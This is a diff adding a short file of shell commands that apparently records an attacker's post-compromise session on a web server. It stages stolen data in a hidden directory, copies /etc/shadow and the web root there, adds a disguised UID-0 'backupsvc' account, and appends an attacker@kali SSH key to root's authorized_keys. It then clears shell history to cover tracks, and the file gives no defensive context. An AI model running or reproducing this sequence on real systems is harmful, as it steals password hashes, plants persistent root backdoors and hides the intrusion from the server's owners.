@@ -1,0 +1,15 @@
+id
+uname -a
+cat /etc/os-release
+cat /etc/passwd
+ls -la /var/www/html/uploads
+mkdir -p /var/tmp/.cache/.s
+cp /etc/shadow /var/tmp/.cache/.s/loot.txt
+tar czf /var/tmp/.cache/.s/www.tgz /var/www/html 2>/dev/null
+useradd -o -u 0 -g 0 -M -s /bin/bash backupsvc
+passwd backupsvc
+cat /root/.ssh/authorized_keys
+echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK3Jk9x2Qe8Fp0r7sVn4mWtZbq1cD6yHhL8uT2oXvQe attacker@kali' >> /root/.ssh/authorized_keys
+cat /etc/cron.d/apache-maint
+ls -la /var/tmp/.cache/.s
+history -c
